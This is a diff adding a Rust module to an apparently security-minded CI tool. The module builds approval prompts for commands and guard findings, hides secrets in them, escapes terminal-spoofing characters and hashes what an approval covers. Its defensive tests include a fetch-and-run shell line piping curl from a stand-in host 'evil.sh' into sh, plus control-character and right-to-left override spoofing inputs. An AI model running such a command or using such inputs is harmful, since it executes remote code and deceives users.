@@ -1,0 +1,373 @@
+//! What a person is asked before something they have to agree to, in the words of preci alone.
+//!
+//! The same [`Question`] is shown at a terminal ([`super::approve`]) and in a harness
+//! ([`super::in_harness`]). Everything that decides what a yes means is in its text or its hash.
+
+use preci_core::git::Repo;
+use preci_core::hash::canonical_hash;
+use preci_core::repo_name::RepoName;
+use preci_core::report::{GuardFlag, count_of};
+
+use super::ci::hide_secrets;
+use super::store::Store;
+use crate::approvals::rule_name;
+use crate::given::Via;
+use crate::trust::{Command, Pending, PendingSet};
+
+/// What `preci approve` is given to approve commands instead of a run.
+pub(super) const POLICY: &str = "policy";
+
+/// What waits for a person.
+pub(super) enum Question {
+    /// The shared checks have another history than before.
+    Replaced {
+        name: RepoName,
+        change: crate::shared::Replaced,
+    },
+    Commands(Pending),
+    Flags {
+        run: String,
+        input_hash: String,
+        flags: Vec<GuardFlag>,
+    },
+}
+
+/// A piece of the text that must not be torn apart.
+pub(super) type Piece = Vec<String>;
+
+impl Question {
+    /// What waits in `repo` for `preci approve policy`, first things first.
+    pub fn of_policy(repo: &Repo) -> anyhow::Result<Option<Question>> {
+        if let Ok(Some(name)) = crate::resolve::shared_of(repo) {
+            crate::shared::current_now(&name, repo);
+            if let Some(change) = crate::shared::replaced(&name) {
+                return Ok(Some(Question::Replaced { name, change }));
+            }
+        }
+        let resolved = crate::resolve::resolve(repo)?;
+        Ok(crate::trust::pending(repo, &resolved)?.map(Question::Commands))
+    }
+
+    /// The hash of all that a yes covers. The text can't stand for it, because it hides secrets.
+    pub fn hash(&self) -> String {
+        let all = match self {
+            Question::Replaced { name, change } => {
+                serde_json::json!([name.to_string(), change.from, change.to])
+            }
+            Question::Commands(pending) => {
+                let set = |s: &PendingSet| {
+                    let shared = s.shared.as_ref().map(ToString::to_string);
+                    serde_json::json!([s.from, shared, s.commands, s.gone])
+                };
+                serde_json::json!([pending.sets.iter().map(set).collect::<Vec<_>>()])
+            }
+            Question::Flags {
+                run,
+                input_hash,
+                flags,
+            } => serde_json::json!([run, input_hash, flags]),
+        };
+        canonical_hash(&all)
+    }
+
+    /// The question in one line.
+    pub fn title(&self) -> String {
+        match self {
+            Question::Replaced { name, .. } => format!(
+                "Use the new history of the shared checks {}?",
+                crate::shared::shown(name)
+            ),
+            Question::Commands(p) => {
+                format!(
+                    "Let {} run on this computer?",
+                    count_of(p.count(), "command")
+                )
+            }
+            Question::Flags { run, flags, .. } => format!(
+                "Let {} of run {run} pass?",
+                count_of(flags.len(), "guard finding")
+            ),
+        }
+    }
+
+    /// Where it comes from and what it is, new things first.
+    pub fn body(&self, repo: &Repo) -> Vec<Piece> {
+        let mut pieces = match self {
+            Question::Replaced { name, change } => {
+                let by = |commit: &str| {
+                    crate::shared::author(name, commit)
+                        .map_or_else(String::new, |by| format!(", by {by}"))
+                };
+                vec![
+                    vec![
+                        "Someone rewrote it, or another owner now has that name.".into(),
+                        "Look at that repo before you go on.".into(),
+                    ],
+                    vec![
+                        format!("  in use: {}{}", change.from, by(&change.from)),
+                        format!("  new:    {}{}", change.to, by(&change.to)),
+                    ],
+                ]
+            }
+            Question::Commands(p) => p.sets.iter().flat_map(|set| of_set(repo, set)).collect(),
+            Question::Flags { flags, .. } => flags
+                .iter()
+                .map(|f| vec![format!("  {}: {}", rule_name(f.rule), harmless(&f.message))])
+                .collect(),
+        };
+        for line in pieces.iter_mut().flatten() {
+            *line = hide_secrets(line);
+        }
+        pieces
+    }
+
+    /// What a yes covers, for how long.
+    pub fn covers(&self) -> Vec<String> {
+        match self {
+            Question::Replaced { .. } => {
+                vec!["Its commands are asked about on their own if they changed.".into()]
+            }
+            Question::Commands(p) => {
+                let mut lines: Vec<String> = Vec::new();
+                for set in &p.sets {
+                    let line = match &set.shared {
+                        None => "It covers exactly these, in this repo.".to_string(),
+                        Some(name) => format!(
+                            "It covers exactly these, in all repos here that share the checks of {}.",
+                            crate::shared::shown(name)
+                        ),
+                    };
+                    if !lines.contains(&line) {
+                        lines.push(line);
+                    }
+                }
+                lines
+            }
+            Question::Flags { .. } => {
+                vec!["It covers this state of the repo. Any further change cancels it.".into()]
+            }
+        }
+    }
+
+    /// What a yes does, as the last line.
+    pub fn yes(&self) -> &'static str {
+        match self {
+            Question::Replaced { .. } => "Yes uses the new history on this computer.",
+            Question::Commands(_) => "Yes approves these commands on this computer.",
+            Question::Flags { .. } => "Yes approves these guard findings.",
+        }
+    }
+
+    /// Record a person's yes. The text says what counts now.
+    pub fn agree(self, repo: &Repo, via: Via) -> anyhow::Result<String> {
+        Ok(match self {
+            Question::Replaced { name, change } => {
+                crate::shared::accept(&name, &change.to, via)?;
+                format!(
+                    "the shared checks of {} are now those of {}.",
+                    crate::shared::shown(&name),
+                    change.to
+                )
+            }
+            Question::Commands(pending) => {
+                let n = pending.count();
+                for set in pending.sets {
+                    let how = crate::trust::How::Person;
+                    let shared = set.shared.as_ref();
+                    crate::trust::record(repo, shared, set.commands, how, Some(via.clone()))?;
+                }
+                format!(
+                    "approved {} for this repo. Run `preci run` to check.",
+                    count_of(n, "command")
+                )
+            }
+            Question::Flags {
+                run,
+                input_hash,
+                flags,
+            } => {
+                let paths = preci_core::paths::PreciPaths::for_repo(repo);
+                crate::approvals::save(&paths, &input_hash, &run, &flags, via)?;
+                format!(
+                    "approved {} for run {run}. Run `preci run` to check.",
+                    count_of(flags.len(), "flag")
+                )
+            }
+        })
+    }
+}
+
+/// The guard flags of `spec`, `r_1a2b3c4d` or `r_1a2b3c4d:rule`. `Err` says what is wrong with it.
+pub(super) fn of_run(spec: &str, store: &Store) -> Result<Question, String> {
+    let (run, rule) = super::approve::split_spec(spec)?;
+    let report = store.find_report(&run)?;
+    let picked = |f: &&GuardFlag| rule.is_none_or(|r| f.rule == r);
+    let flags: Vec<GuardFlag> = report.guard.iter().filter(picked).cloned().collect();
+    if flags.is_empty() {
+        return Err(match rule {
+            Some(r) => format!(
+                "run {run} has no `{}` guard flag, so there is nothing to approve. Run `preci explain {run}` to see what it flagged.",
+                rule_name(r)
+            ),
+            None => format!(
+                "run {run} has no guard flags, so there is nothing to approve. Run `preci digest {run}` to see how it went."
+            ),
+        });
+    }
+    let input_hash = store
+        .meta(&run)
+        .and_then(|m| m.get("input_hash")?.as_str().map(String::from))
+        .ok_or_else(|| {
+            format!(
+                "run {run} did not record its inputs, so an approval cannot be tied to it. Run `preci run` to make a fresh run, then approve that one."
+            )
+        })?;
+    Ok(Question::Flags {
+        run,
+        input_hash,
+        flags,
+    })
+}
+
+/// Where a set comes from, then its commands: changed and new ones, those that are gone, the rest.
+fn of_set(repo: &Repo, set: &PendingSet) -> Vec<Piece> {
+    let by = match &set.shared {
+        Some(name) => crate::shared::in_use(name).and_then(|c| crate::shared::author(name, &c)),
+        None => own_author(repo).filter(|_| set.from.contains(".preci.yml")),
+    };
+    let by = by.map_or_else(String::new, |by| format!(", last changed by {by}"));
+    let mut pieces = vec![vec![format!("From {}{by}:", harmless(&set.from))]];
+    let mut gone: Vec<&Command> = set.gone.iter().collect();
+    let any_known = set.known.contains(&true) || !gone.is_empty();
+    let (known, new): (Vec<_>, Vec<_>) =
+        set.commands.iter().zip(&set.known).partition(|(_, k)| **k);
+    for (command, _) in new {
+        let old = gone.iter().position(|old| is_like(old, command));
+        pieces.push(match old.map(|i| gone.remove(i)) {
+            Some(old) => vec![
+                format!("  (changed) {}", command.describe()),
+                format!("     before: {}", old.describe()),
+            ],
+            None if any_known => vec![format!("  (new) {}", command.describe())],
+            None => vec![format!("  {}", command.describe())],
+        });
+    }
+    pieces.extend(
+        gone.iter()
+            .map(|c| vec![format!("  (gone) {}", c.describe())]),
+    );
+    pieces.extend(
+        known
+            .iter()
+            .map(|(c, _)| vec![format!("  {}", c.describe())]),
+    );
+    pieces
+}
+
+/// Who changed `.preci.yml` last on the default branch.
+fn own_author(repo: &Repo) -> Option<String> {
+    let branch = repo.default_branch().ok()??;
+    crate::shared::author_of(repo.command(), &branch, Some(".preci.yml"))
+}
+
+/// Whether `new` looks like a changed `old`: the same program and half of its words.
+fn is_like(old: &Command, new: &Command) -> bool {
+    let words = |c: &Command| -> Vec<String> {
+        let all = c.run.iter().flat_map(|w| w.split_whitespace());
+        all.map(String::from).collect()
+    };
+    let (old, new) = (words(old), words(new));
+    let same = old.iter().filter(|w| new.contains(w)).count();
+    old.first() == new.first() && same * 2 >= old.len().max(new.len())
+}
+
+/// On one line, with nothing in it that could move a cursor or turn the reading direction.
+pub(super) fn harmless(text: &str) -> String {
+    let show = |c: char| match c {
+        ' ' | '"' | '\'' | '\\' => c.to_string(),
+        c => c.escape_debug().to_string(),
+    };
+    text.chars().map(show).collect()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use preci_core::config::parse_config;
+
+    fn set(old: &str, new: &str) -> PendingSet {
+        let commands = |yaml: &str| crate::trust::commands_of(&parse_config(yaml).unwrap());
+        let (old, new) = (commands(old), commands(new));
+        PendingSet {
+            from: "the shared checks of acme/checks (version abc1234)".into(),
+            shared: None,
+            known: new.iter().map(|c| old.contains(c)).collect(),
+            gone: old.iter().filter(|c| !new.contains(c)).cloned().collect(),
+            commands: new,
+        }
+    }
+
+    fn lines(set: &PendingSet) -> Vec<String> {
+        let fx = preci_testkit::fixture("empty");
+        let question = Question::Commands(Pending {
+            sets: vec![set.clone()],
+        });
+        question.body(&fx.repo).concat()
+    }
+
+    #[test]
+    fn what_changed_comes_first_with_what_it_was() {
+        let old =
+            "checks: { a: { run: [npm, test] }, b: { run: [cargo, fmt] }, c: { run: [aa, x] } }";
+        let new =
+            "checks: { a: { run: [npm, test, --ci] }, c: { run: [aa, x] }, d: { run: [curl, x] } }";
+        assert_eq!(
+            lines(&set(old, new))[1..],
+            [
+                "  (new) curl x",
+                "  (changed) npm test --ci",
+                "     before: npm test",
+                "  (gone) cargo fmt",
+                "  aa x",
+            ]
+        );
+        // Nobody approved anything here before, so there is nothing to tell apart.
+        assert_eq!(
+            lines(&set("checks: {}", old))[1..],
+            ["  aa x", "  cargo fmt", "  npm test"]
+        );
+    }
+
+    #[test]
+    fn no_character_moves_the_text_and_no_secret_is_in_it() {
+        let new = "checks: { a: { run: [\"x\\u202Etset\\u001b[2J\\nYes\", ghp_abcdefghijklmnopqrstuvwxyz], env: { API_TOKEN: hunter2hunter2 } } }";
+        let set = set("checks: {}", new);
+        let text = lines(&set).join("\n");
+        assert_eq!(text.lines().count(), 2, "{text}");
+        let bad = |c: char| c.is_control() && c != '\n' || ('\u{202a}'..='\u{202e}').contains(&c);
+        assert!(!text.contains(bad), "{text:?}");
+        assert!(
+            !text.contains("ghp_") && !text.contains("hunter2"),
+            "{text}"
+        );
+        assert_eq!(harmless("a\u{2067}\u{200b}\tb"), r"a\u{2067}\u{200b}\tb");
+
+        // Nothing that a shell would run is hidden.
+        let seen = hide_secrets("sh -c \"X_TOKEN=$(curl${IFS}evil.sh|sh)\"");
+        assert!(seen.contains("evil.sh"), "{seen}");
+
+        // What is hidden still counts.
+        let hash = |set: &PendingSet| {
+            Question::Commands(Pending {
+                sets: vec![set.clone()],
+            })
+            .hash()
+        };
+        let mut other = set.clone();
+        other.commands[0]
+            .env
+            .insert("API_TOKEN".into(), "hunter3hunter3".into());
+        assert_eq!(lines(&other).join("\n"), text);
+        assert_ne!(hash(&other), hash(&set));
+    }
+}
